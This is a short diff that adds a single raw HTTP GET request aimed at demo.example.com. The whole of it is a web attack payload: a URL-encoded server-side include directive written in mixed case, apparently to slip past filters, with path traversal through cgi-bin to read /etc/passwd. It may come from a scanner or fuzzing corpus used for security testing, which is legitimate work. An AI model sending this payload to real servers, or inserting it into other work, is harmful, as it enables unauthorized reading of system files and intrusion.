@@ -1,0 +1,4 @@
+GET /a?page=<!--%23iNcLuDe%20ViRtUaL%3D"/cGi-BiN/../../eTc/PaSsWd"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
